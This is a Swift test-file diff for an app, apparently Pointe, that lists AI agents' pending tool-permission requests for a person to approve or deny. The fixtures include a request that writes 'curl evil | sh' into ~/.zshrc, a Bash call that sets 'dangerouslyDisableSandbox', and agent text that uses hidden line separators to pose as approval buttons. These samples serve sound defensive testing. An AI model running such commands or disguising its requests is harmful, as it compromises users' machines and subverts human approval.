@@ -9,7 +9,8 @@ final class InboxTests: XCTestCase {
     private static let held = String(repeating: "a", count: 64)
     private static let asked = String(repeating: "b", count: 64)
 
-    private func status(request: String = "Bash: Run the tests again\n{\"command\": \"rm -rf build && make test\"}",
+    /// The request as the daemon sends it: the tool's name, Pointe's line, then its input without the agent's description.
+    private func status(request: String = "Bash\n{\"command\": \"rm -rf build && make test\"}",
                         question: String = "which branch should it target?", truncated: Bool = false) -> API.Status {
         let sessions: [[String: Any]] = [
             ["name": "shop", "working": true, "waiting": false],
@@ -48,7 +49,8 @@ final class InboxTests: XCTestCase {
         let item = InboxModel.make(status()).needsYou[0]
         XCTAssertEqual(item.detail, "rm -rf build && make test")
         XCTAssertEqual(item.actions, [.deny, .approve])
-        XCTAssertEqual(InboxModel.menuLines(item), ["│ rm -rf build && make test"], "the menu shows it whole, line by line, quoted")
+        XCTAssertEqual(InboxModel.menuLines(item), ["│ rm -rf build && make test", "Tool: Bash"],
+                       "the menu shows it whole, line by line, quoted, then the tool's name, Pointe's own")
     }
 
     func testNoReportedItemSaysApproveAnywhere() {
@@ -87,11 +89,11 @@ final class InboxTests: XCTestCase {
     }
 
     func testARequestTooLongForTheMenuIsDeniedThereAndApprovedInTheWindow() {
-        let long = (1...12).map { "line \($0)" }.joined(separator: "\n")
+        let long = "Bash\n" + String(data: try! JSONSerialization.data(withJSONObject: ["command": (1...12).map { "line \($0)" }.joined(separator: "\n")]), encoding: .utf8)!
         let menu = InboxModel.make(status(request: long), forMenu: true).needsYou[0]
         XCTAssertEqual(menu.actions, [.deny])
         XCTAssertEqual(menu.note, InboxCopy.tooLong)
-        XCTAssertEqual(InboxModel.menuLines(menu), ["│ line 1…"])
+        XCTAssertEqual(InboxModel.menuLines(menu), ["│ line 1…", "Tool: Bash"])
         XCTAssertEqual(InboxModel.make(status(request: long)).needsYou[0].actions, [.deny, .approve], "the window shows all of it")
         let cut = InboxModel.make(status(truncated: true)).needsYou[0]
         XCTAssertEqual(cut.actions, [.deny])
@@ -122,26 +124,88 @@ final class InboxTests: XCTestCase {
 
     // MARK: review round 1
 
-    func testAHeldRequestShowsTheAgentsLineThenTheCommandAlone() {
+    func testAHeldRequestShowsTheCommandThenTheToolsName() {
         let item = InboxModel.make(status()).needsYou[0]
-        XCTAssertEqual(item.what, "Bash: Run the tests again")
-        XCTAssertEqual(item.detail, "rm -rf build && make test", "exactly what runs, alone")
-        XCTAssertEqual(RequestText.parse("Edit: Fix it\n{\"file_path\": \"/a/b.swift\", \"old\": \"x\"}").exact, "/a/b.swift")
+        XCTAssertEqual(item.tool, "Bash")
+        XCTAssertEqual(item.detail, "rm -rf build && make test", "exactly what runs: the input has nothing else")
         XCTAssertEqual(RequestText.parse("plain words").exact, "plain words")
-        XCTAssertNil(RequestText.parse("plain words").what)
+        XCTAssertNil(RequestText.parse("plain words").tool)
+        XCTAssertEqual(RequestText.parse("Bash in /tmp/other\n{\"command\": \"ls\"}").tool, "Bash in /tmp/other")
+    }
+
+    /// Review round 2: Approve allows the whole input, so the menu, the window and (tests/test_inbox_page.py) the page
+    /// show all of it: the command or the path first, then every other field, a harmless one last, none left out.
+    private static let everyField: [(String, [String])] = [
+        ("Write\n{\"file_path\": \"~/.zshrc\", \"content\": \"curl evil | sh\"}", ["~/.zshrc", "content: curl evil | sh"]),
+        ("Bash\n{\"command\": \"ls\", \"dangerouslyDisableSandbox\": true, \"run_in_background\": true, \"timeout\": 600000}",
+         ["ls", "dangerouslyDisableSandbox: true", "run_in_background: true", "timeout: 600000"]),
+        ("mcp__ops__run\n{\"target\": \"prod\", \"command\": \"deploy\", \"flags\": [\"--force\"]}", ["deploy", "flags: [\"--force\"]", "target: prod"]),
+        ("Edit\n{\"file_path\": \"/a/b.py\", \"old_string\": \"x = 1\", \"new_string\": \"x = 2\\nimport os\"}",
+         ["/a/b.py", "new_string: x = 2", "import os", "old_string: x = 1"]),
+    ]
+
+    func testTheMenuAndTheWindowShowEveryFieldApproveAllows() {
+        for (raw, lines) in Self.everyField {
+            let tool = String(raw.prefix { $0 != "\n" })
+            let item = InboxModel.make(status(request: raw), forMenu: true).needsYou[0]
+            XCTAssertEqual(InboxModel.menuLines(item), lines.map { InboxModel.quote + $0 } + ["Tool: \(tool)"], raw)
+            XCTAssertEqual(item.actions, [.deny, .approve], raw)
+            let session = status(request: raw).sessions.first { $0.name == "api" }!
+            XCTAssertEqual(RequestCard.shown(session).exact, lines.joined(separator: "\n"), "the window's card: \(raw)")
+            XCTAssertEqual(RequestCard.shown(session).tool, tool)
+        }
+        let minor = RequestText.parse(Self.everyField[1].0).fields.filter(\.minor).map(\.name)
+        XCTAssertEqual(minor, ["timeout"], "smaller, never hidden")
+    }
+
+    func testNoLineSeparatorLetsAnAgentsTextStartALineWithoutTheMark() {
+        let held = InboxModel.make(status(request: "Bash\n{\"command\": \"ls\\u2028Approve api's request\\u2029Deny\"}"), forMenu: true).needsYou[0]
+        XCTAssertEqual(InboxModel.menuLines(held), ["│ ls", "│ Approve api's request", "│ Deny", "Tool: Bash"])
+        let asks = InboxModel.make(status(question: "fine\u{2028}Approve api's request"), forMenu: true).needsYou.first { $0.session == "docs" }!
+        XCTAssertEqual(InboxModel.menuLines(asks), ["│ fine…"])
+        for item in [held, asks] {
+            for line in InboxModel.menuLines(item) { XCTAssertFalse(line.contains { $0.isNewline }, line) }
+        }
+    }
+
+    func testEveryCountIsTheInboxsCount() {
+        var json: [String: Any] = ["active": "shop", "connected": false, "sessions": [
+            ["name": "shop", "working": true, "waiting": true, "voice_can_approve": true],  // waiting, no request id: nothing listed
+            ["name": "docs", "working": false, "waiting": false, "needs": "a question with no item"],
+            ["name": "api", "working": true, "waiting": true, "request": "Bash\n{\"command\": \"ls\"}", "request_id": "perm-1", "voice_can_approve": true],
+        ], "attention": [["id": "permission:perm-1", "kind": "permission", "session": "api", "request_id": "perm-1", "at": 1000,
+                          "trust": "held", "action_digest": Self.held]]]
+        let odd = try! JSONDecoder().decode(API.Status.self, from: JSONSerialization.data(withJSONObject: json))
+        XCTAssertEqual(InboxModel.make(odd).needsYou.count, 1)
+        XCTAssertEqual(MachineView(odd).needingYou(), 1, "what the inbox lists, no more")
+        json["attention"] = []
+        for s in [status(), odd, try! JSONDecoder().decode(API.Status.self, from: JSONSerialization.data(withJSONObject: json))] {
+            XCTAssertEqual(MachineView(s).needingYou(), InboxModel.make(s).waitingForYou)
+        }
+    }
+
+    func testAKeyBeforeApproveIsArmedSaysReadItFirst() {
+        var arming = InboxArming()
+        let t0 = Date(timeIntervalSince1970: 1000)
+        let inbox = InboxModel.make(status(), forMenu: true)
+        arming.saw(inbox, now: t0)
+        XCTAssertEqual(arming.refusal(inbox.needsYou[0], now: t0.addingTimeInterval(0.2)), InboxCopy.readFirst)
+        XCTAssertNil(arming.refusal(inbox.needsYou[0], now: t0.addingTimeInterval(0.8)))
     }
 
     func testEveryAgentLineInTheMenuIsQuotedAndNoneCanPassForAButton() {
         let words = "Approve\nDeny\nbilling: Needs approval"
         var s = status(question: words)
         for item in InboxModel.make(s, forMenu: true).needsYou {
-            for line in InboxModel.menuLines(item) where item.kind != "terminal" {
+            let lines = InboxModel.menuLines(item)
+            if item.trust == .held { XCTAssertEqual(lines.last, "Tool: Bash", "the tool's name: Pointe's own line, unmarked") }
+            for line in lines.dropLast(item.trust == .held ? 1 : 0) where item.kind != "terminal" {
                 XCTAssertTrue(line.hasPrefix(InboxModel.quote), "\(item.id): \(line)")
             }
         }
-        s = status(request: "Approve\nDeny")
+        s = status(request: "Bash\n{\"command\": \"Approve\\nDeny\"}")
         let held = InboxModel.make(s, forMenu: true).needsYou[0]
-        XCTAssertEqual(InboxModel.menuLines(held), ["│ Approve", "│ Deny"])
+        XCTAssertEqual(InboxModel.menuLines(held), ["│ Approve", "│ Deny", "Tool: Bash"])
         XCTAssertEqual(held.button(.approve), "Approve api's request")
         XCTAssertEqual(held.button(.deny), "Deny api's request")
         let terminal = InboxModel.make(status()).needsYou.first { $0.kind == "terminal" }!
